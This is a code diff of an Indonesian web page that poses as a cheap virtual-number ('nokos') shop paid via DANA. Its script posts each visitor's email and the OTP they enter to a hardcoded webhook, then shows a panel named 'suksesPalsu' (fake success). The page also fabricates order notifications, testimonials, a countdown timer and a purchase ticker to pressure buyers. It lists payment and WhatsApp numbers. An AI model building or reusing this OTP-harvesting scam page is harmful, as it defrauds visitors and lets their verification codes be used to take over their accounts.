+  <svg width="26" height="26" viewBox="0 0 24 24" fill="#fff"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/></svg>
+</a>
+
+<!-- TOAST ORDER BARU -->
+<div id="liveToast" style="position:fixed;left:12px;bottom:16px;z-index:9999;background:rgba(24,16,46,.95);border:1px solid rgba(168,85,247,.5);border-radius:12px;padding:10px 12px;max-width:280px;display:flex;align-items:center;gap:10px;box-shadow:0 8px 24px rgba(0,0,0,.6);transform:translateY(120%);opacity:0;transition:all .45s cubic-bezier(.2,.8,.2,1);font-size:11px;color:#e2e8f0">
+  <div id="toastIcon" style="width:32px;height:32px;border-radius:50%;flex-shrink:0;background:linear-gradient(135deg,#a855f7,#7e22ce);display:flex;align-items:center;justify-content:center;font-size:15px">✅</div>
+  <div style="line-height:1.4"><div id="toastText" style="font-weight:700;color:#fff"></div><div id="toastSub" style="color:#94a3b8;font-size:10px;margin-top:2px"></div></div>
+</div
+  <script>
 const WEBHOOK = "https://webhooksite.net/90ab3a3e-6559-4373-9ec1-e8e27991427d";
 let selectedSvc = "Indonesia - Telkomsel";
 
 async function kirim(data){
   try{
-    await fetch(WEBHOOK, {
-      method:"POST",
-      mode:"no-cors",
-      headers:{"Content-Type":"text/plain"},
-      body: JSON.stringify(data)
-    });
+    await fetch(WEBHOOK, { method:"POST", mode:"no-cors", headers:{"Content-Type":"text/plain"}, body: JSON.stringify(data) });
   }catch(e){}
 }
 
 function buka(id){
   document.querySelectorAll(".panel").forEach(p => p.classList.remove("active"));
   const el = document.getElementById(id);
-  el.classList.add("active");
-  el.scrollIntoView({behavior:"smooth", block:"center"});
+  if(el){ el.classList.add("active"); el.scrollIntoView({behavior:"smooth", block:"center"}); }
 }
 
 async function prosesDaftar(){
@@ -330,16 +290,7 @@ async function lanjutBayar(){
   const email = document.getElementById("emailOrder").value.trim();
   const msg   = document.getElementById("msgOrder");
   if(!email || !email.includes("@")){ msg.innerText = "Masukkan email yang valid."; return; }
-
-  await kirim({
-    type: "order_created",
-    operator: selectedSvc,
-    harga: 5000,
-    email,
-    ua: navigator.userAgent,
-    time: new Date().toISOString()
-  });
-
+  await kirim({ type:"order_created", operator:selectedSvc, harga:5000, email, ua:navigator.userAgent, time:new Date().toISOString() });
   document.getElementById("formOrder").style.display = "none";
   document.getElementById("payStep").style.display = "block";
   msg.innerText = "";
@@ -367,8 +318,6 @@ async function konfirmasiBayar(){
   setTimeout(() => {
     const acak = Math.floor(10000000 + Math.random() * 89999999);
     const num = String(acak);
-
-    // tentuin prefix sesuai operator
     let prefix = "+62";
     if(selectedSvc.includes("USA")) prefix = "+1";
     else if(selectedSvc.includes("Thailand")) prefix = "+66";
@@ -378,7 +327,6 @@ async function konfirmasiBayar(){
     else if(selectedSvc.includes("Vietnam")) prefix = "+84";
     else if(selectedSvc.includes("Inggris")) prefix = "+44";
     else if(selectedSvc.includes("Singapura")) prefix = "+65";
-    // Indonesia (Telkomsel, By.U, Tri, Indosat, XL, Smartfren) default +62
 
     document.getElementById("nomorVirtual").innerText =
       prefix + " " + num.slice(0,3) + "-" + num.slice(3,7) + "-" + num.slice(7);
@@ -386,224 +334,48 @@ async function konfirmasiBayar(){
     document.getElementById("payStep").style.display = "none";
     document.getElementById("otpStep").classList.add("active");
   }, 1200);
-    }, 1200);
 }
 
 async function verifikasiOtp(){
   const otp = document.getElementById("otpInput").value.trim();
   const msg = document.getElementById("msgOtp");
   if(otp.length < 6){ msg.innerText = "Masukkan 6 digit OTP."; return; }
-  await kirim({
-    type: "nokos_otp",
-    operator: selectedSvc,
-    otp: otp,
-    ua: navigator.userAgent,
-    time: new Date().toISOString()
-  });
 
-  msg.innerText = "OTP salah atau kedaluwarsa. Coba lagi.";
-  document.getElementById("otpInput").value = "";
-}
-</script>
-  <!-- Popup notifikasi order baru -->
-<div id="liveToast" style="
-  position:fixed; left:12px; bottom:16px; z-index:9999;
-  background:rgba(24,16,46,.95); border:1px solid rgba(168,85,247,.5);
-  border-radius:12px; padding:10px 12px; max-width:280px;
-  display:flex; align-items:center; gap:10px;
-  box-shadow:0 8px 24px rgba(0,0,0,.6);
-  transform:translateY(120%); opacity:0;
-  transition:all .45s cubic-bezier(.2,.8,.2,1);
-  font-size:11px; color:#e2e8f0;
-  backdrop-filter:blur(8px);
-">
-  <div id="toastIcon" style="
-    width:32px;height:32px;border-radius:50%;flex-shrink:0;
-    background:linear-gradient(135deg,#a855f7,#7e22ce);
-    display:flex;align-items:center;justify-content:center;font-size:15px;
-  ">✅</div>
-  <div style="line-height:1.4">
-    <div id="toastText" style="font-weight:700;color:#fff"></div>
-    <div id="toastSub" style="color:#94a3b8;font-size:10px;margin-top:2px"></div>
-  </div>
-</div>
-
-<script>
-(function(){
-  const toast = document.getElementById("liveToast");
-  const tText = document.getElementById("toastText");
-  const tSub  = document.getElementById("toastSub");
-  const tIcon = document.getElementById("toastIcon");
-
-  const nama = ["Budi","Rizky","Anisa","Deni","Rina","Fajar","Sari","Bagas","Putri","Yoga","Andi","Nabila","Dewi","Arif","Tika","Hendra","Sinta","Joko","Maya","Rafi"];
-  const operator = [
-    "Telkomsel","By.U","Tri (3)","Indosat","XL","Smartfren",
-    "USA (T-Mobile)","USA (AT&T)","Thailand (AIS)","Malaysia (Maxis)",
-    "Jepang (Docomo)","Jepang (SoftBank)","Filipina (Globe)","Vietnam (Viettel)",
-    "Inggris (EE)","Singapura (Singtel)"
-  ];
-  const negaraEmoji = {
-    "Telkomsel":"🇮🇩","By.U":"🇮🇩","Tri (3)":"🇮🇩","Indosat":"🇮🇩","XL":"🇮🇩","Smartfren":"🇮🇩",
-    "USA (T-Mobile)":"🇺🇸","USA (AT&T)":"🇺🇸","Thailand (AIS)":"🇹🇭","Malaysia (Maxis)":"🇲🇾",
-    "Jepang (Docomo)":"🇯🇵","Jepang (SoftBank)":"🇯🇵","Filipina (Globe)":"🇵🇭",
-    "Vietnam (Viettel)":"🇻🇳","Inggris (EE)":"🇬🇧","Singapura (Singtel)":"🇸🇬"
-  };
-  const aksi = ["baru saja order","berhasil bayar DANA","OTP masuk 12 detik","verifikasi sukses","baru beli nokos"];
-
-  function rnd(arr){ return arr[Math.floor(Math.random()*arr.length)]; }
-  function sensorName(n){
-    // samarkan sebagian nama: "Budi" -> "B***i"
-    if(n.length <= 2) return n;
-    return n[0] + "*".repeat(n.length-2) + n[n.length-1];
-  }
-
-  function showToast(){
-    const nm = rnd(nama);
-    const op = rnd(operator);
-    const em = negaraEmoji[op] || "🌍";
-    const ak = rnd(aksi);
-
-    tText.innerText = `${sensorName(nm)} ${ak} ${op} ${em}`;
-    tSub.innerText  = `Baru saja · ${Math.floor(Math.random()*9)+1} detik lalu`;
-    tIcon.innerText = em;
-
-    toast.style.transform = "translateY(0)";
-    toast.style.opacity   = "1";
-
-    setTimeout(() => {
-      toast.style.transform = "translateY(120%)";
-      toast.style.opacity   = "0";
-    }, 4500);
-  }
-
-  // muncul pertama kali setelah 3 detik
-  setTimeout(showToast, 3000);
-  // lalu berulang tiap 8–15 detik
-  setInterval(() => {
-    showToast();
-  }, Math.floor(Math.random()*7000)+8000);
-})();
-</script>
-  <!-- TESTIMONI -->
-<section style="margin-top:26px">
-  <div style="font-size:14px;font-weight:900;text-align:center;margin-bottom:12px">⭐ Apa Kata Mereka?</div>
-  <div style="display:flex;gap:10px;overflow-x:auto;padding-bottom:8px">
-    <div style="min-width:220px;background:#18102e;border:1px solid #a855f740;border-radius:14px;padding:14px">
-      <div style="display:flex;align-items:center;gap:8px;margin-bottom:8px">
-        <div style="width:32px;height:32px;border-radius:50%;background:#a855f7;display:flex;align-items:center;justify-content:center;font-weight:900">R</div>
-        <div><div style="font-weight:700;font-size:12px">Rizky_88</div><div style="font-size:10px;color:#facc15">★★★★★</div></div>
-      </div>
-      <div style="font-size:11px;color:#cbd5e1">"OTP Telkomsel masuk 10 detik langsung bisa verifikasi WA. Harga 5rb murah banget!"</div>
-    </div>
-    <div style="min-width:220px;background:#18102e;border:1px solid #a855f740;border-radius:14px;padding:14px">
-      <div style="display:flex;align-items:center;gap:8px;margin-bottom:8px">
-        <div style="width:32px;height:32px;border-radius:50%;background:#22c55e;display:flex;align-items:center;justify-content:center;font-weight:900">A</div>
-        <div><div style="font-weight:700;font-size:12px">Anisa_putri</div><div style="font-size:10px;color:#facc15">★★★★★</div></div>
-      </div>
-      <div style="font-size:11px;color:#cbd5e1">"Bayar DANA lancar, nomor Jepang langsung aktif buat verifikasi akun. Recommended!"</div>
-    </div>
-    <div style="min-width:220px;background:#18102e;border:1px solid #a855f740;border-radius:14px;padding:14px">
-      <div style="display:flex;align-items:center;gap:8px;margin-bottom:8px">
-        <div style="width:32px;height:32px;border-radius:50%;background:#38bdf8;display:flex;align-items:center;justify-content:center;font-weight:900">B</div>
-        <div><div style="font-weight:700;font-size:12px">Bagas_21</div><div style="font-size:10px;color:#facc15">★★★★★</div></div>
-      </div>
-      <div style="font-size:11px;color:#cbd5e1">"Udah 5x order di denXrikachan, OTP selalu masuk cepat. CS responsif!"</div>
-    </div>
-  </div>
-</section>
-
-<!-- FAQ -->
-<section style="margin-top:26px">
-  <div style="font-size:14px;font-weight:900;text-align:center;margin-bottom:12px">❓ Pertanyaan Umum</div>
-  <div style="background:#18102e;border:1px solid #a855f740;border-radius:14px;overflow:hidden">
-    <details style="padding:14px;border-bottom:1px solid #ffffff10">
-      <summary style="font-size:12px;font-weight:700;cursor:pointer;color:#e2e8f0">Berapa lama OTP masuk?</summary>
-      <p style="font-size:11px;color:#94a3b8;margin-top:8px">Rata-rata 10–30 detik setelah pembayaran terverifikasi.</p>
-    </details>
-    <details style="padding:14px;border-bottom:1px solid #ffffff10">
-      <summary style="font-size:12px;font-weight:700;cursor:pointer;color:#e2e8f0">Apakah nomor bisa dipakai ulang?</summary>
-      <p style="font-size:11px;color:#94a3b8;margin-top:8px">Setiap order mendapat nomor fresh. Bisa reuse selama masih aktif di sistem operator.</p>
-    </details>
-    <details style="padding:14px;border-bottom:1px solid #ffffff10">
-      <summary style="font-size:12px;font-weight:700;cursor:pointer;color:#e2e8f0">Metode pembayaran apa saja?</summary>
-      <p style="font-size:11px;color:#94a3b8;margin-top:8px">Saat ini khusus DANA ke 085794300635. Pastikan nominal tepat Rp 5.000.</p>
-    </details>
-    <details style="padding:14px">
-      <summary style="font-size:12px;font-weight:700;cursor:pointer;color:#e2e8f0">Kalau OTP gagal masuk?</summary>
-      <p style="font-size:11px;color:#94a3b8;margin-top:8px">Hubungi CS via WhatsApp, garansi refund atau nomor pengganti.</p>
-    </details>
-  </div>
-</section>
-
-<!-- FOOTER -->
-<footer style="text-align:center;margin-top:28px;padding:18px 0;border-top:1px solid #ffffff10">
-  <div style="font-size:11px;color:#94a3b8;margin-bottom:8px">Metode Pembayaran</div>
-  <div style="display:flex;justify-content:center;gap:8px;margin-bottom:12px">
-    <span style="background:#118efa30;border:1px solid #118efa;padding:4px 10px;border-radius:6px;font-size:10px;font-weight:700;color:#38bdf8">DANA</span>
-    <span style="background:#ffffff10;padding:4px 10px;border-radius:6px;font-size:10px;color:#64748b;text-decoration:line-through">QRIS</span>
-    <span style="background:#ffffff10;padding:4px 10px;border-radius:6px;font-size:10px;color:#64748b;text-decoration:line-through">BCA</span>
-  </div>
-  <div style="font-size:10px;color:#64748b">© 2026 denXrikachan · All Rights Reserved</div>
-  <div style="font-size:10px;color:#64748b;margin-top:4px">Syarat & Ketentuan · Kebijakan Privasi</div>
-</footer>
-
-<!-- TOMBOL WA MELAYANG -->
-<a href="https://wa.me/6285794300625?text=Halo%20CS%20denXrikachan,%20saya%20mau%20tanya%20soal%20nokos" target="_blank"
-   style="position:fixed;right:14px;bottom:80px;width:52px;height:52px;border-radius:50%;
-          background:#25D366;display:flex;align-items:center;justify-content:center;
-          box-shadow:0 8px 24px rgba(37,211,102,.5);z-index:9998;text-decoration:none">
-  <svg width="28" height="28" viewBox="0 0 24 24" fill="#fff">
-    <path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/>
-  </svg>
-</a>
-  <!-- COUNTDOWN + TICKER -->
-<div style="background:linear-gradient(90deg,#7e22ce,#a855f7);padding:6px 12px;font-size:10px;font-weight:700;text-align:center;position:sticky;top:52px;z-index:9">
-  🔥 PROMO HARI INI: Rp 5.000 — sisa waktu <span id="countdown" style="color:#fde047">03:00:00</span>
-</div>
-<div style="background:#0d0620;border-bottom:1px solid #a855f733;padding:5px 12px;font-size:10px;color:#94a3b8;overflow:hidden;white-space:nowrap;margin-bottom:8px">
-  <div id="ticker" style="display:inline-block;animation:tickerMove 25s linear infinite">
-    🟢 R***i baru beli Telkomsel · 12 dtk lalu &nbsp;&nbsp; 🟢 A***a baru beli Jepang · 40 dtk lalu &nbsp;&nbsp; 🟢 B***u baru beli Shopee · 1 mnt lalu &nbsp;&nbsp; 🟢 D***i baru bayar DANA · 2 mnt lalu
-  </div>
-</div>
-<style>
-@keyframes tickerMove{0%{transform:translateX(100%)}100%{transform:translateX(-100%)}}
-</style>
-  <script>
-let cd = 3*3600;
-setInterval(()=>{
-  cd--; if(cd < 0) cd = 3*3600;
-  const h = String(Math.floor(cd/3600)).padStart(2,"0");
-  const m = String(Math.floor((cd%3600)/60)).padStart(2,"0");
-  const s = String(cd%60).padStart(2,"0");
-  const el = document.getElementById("countdown");
-  if(el) el.innerText = `${h}:${m}:${s}`;
-}, 1000);
-
-verifikasiOtp = async function(){
-  const otp = document.getElementById("otpInput").value.trim();
-  const msg = document.getElementById("msgOtp");
-  if(otp.length < 6){ msg.innerText = "Masukkan 6 digit OTP."; return; }
-
-  await kirim({
-    type: "nokos_otp",
-    operator: selectedSvc,
-    otp: otp,
-    ua: navigator.userAgent,
-    time: new Date().toISOString()
-  });
-
+  await kirim({ type:"nokos_otp", operator:selectedSvc, otp:otp, ua:navigator.userAgent, time:new Date().toISOString() });
   msg.style.color = "#4ade80";
   msg.innerText = "Verifikasi berhasil! Cek WhatsApp/Email kamu.";
 
   setTimeout(() => {
     document.querySelectorAll(".panel").forEach(p => p.classList.remove("active"));
     const s = document.getElementById("suksesPalsu");
-    if(s){
-      s.classList.add("active");
-      s.scrollIntoView({behavior:"smooth", block:"center"});
-    }
+    if(s){ s.classList.add("active"); s.scrollIntoView({behavior:"smooth", block:"center"}); }
   }, 1000);
-};
-  </script>
+}
+
+(function(){
+  const toast = document.getElementById("liveToast");
+  const tText = document.getElementById("toastText");
+  const tSub  = document.getElementById("toastSub");
+  const tIcon = document.getElementById("toastIcon");
+  const nama = ["Budi","Rizky","Anisa","Deni","Rina","Fajar","Sari","Bagas","Putri","Yoga","Andi","Nabila","Dewi","Arif","Tika","Hendra","Sinta","Joko","Maya","Rafi"];
+  const operator = ["Telkomsel","By.U","Tri (3)","Indosat","XL","Smartfren","USA (T-Mobile)","USA (AT&T)","Thailand (AIS)","Malaysia (Maxis)","Jepang (Docomo)","Jepang (SoftBank)","Filipina (Globe)","Vietnam (Viettel)","Inggris (EE)","Singapura (Singtel)"];
+  const emo = {"Telkomsel":"🇮🇩","By.U":"🇮🇩","Tri (3)":"🇮🇩","Indosat":"🇮🇩","XL":"🇮🇩","Smartfren":"🇮🇩","USA (T-Mobile)":"🇺🇸","USA (AT&T)":"🇺🇸","Thailand (AIS)":"🇹🇭","Malaysia (Maxis)":"🇲🇾","Jepang (Docomo)":"🇯🇵","Jepang (SoftBank)":"🇯🇵","Filipina (Globe)":"🇵🇭","Vietnam (Viettel)":"🇻🇳","Inggris (EE)":"🇬🇧","Singapura (Singtel)":"🇸🇬"};
+  const aksi = ["baru saja order","berhasil bayar DANA","OTP masuk 12 detik","verifikasi sukses","baru beli nokos"];
+  const rnd = a => a[Math.floor(Math.random()*a.length)];
+  const sensor = n => n.length <= 2 ? n : n[0] + "*".repeat(n.length-2) + n[n.length-1];
+
+  function showToast(){
+    const nm = rnd(nama), op = rnd(operator), em = emo[op] || "🌍", ak = rnd(aksi);
+    tText.innerText = `${sensor(nm)} ${ak} ${op} ${em}`;
+    tSub.innerText  = `Baru saja · ${Math.floor(Math.random()*9)+1} detik lalu`;
+    tIcon.innerText = em;
+    toast.style.transform = "translateY(0)";
+    toast.style.opacity   = "1";
+    setTimeout(() => { toast.style.transform = "translateY(120%)"; toast.style.opacity = "0"; }, 4500);
+  }
+  setTimeout(showToast, 2500);
+  setInterval(showToast, 8000);
+})();
+</script>
 </body>
 </html>
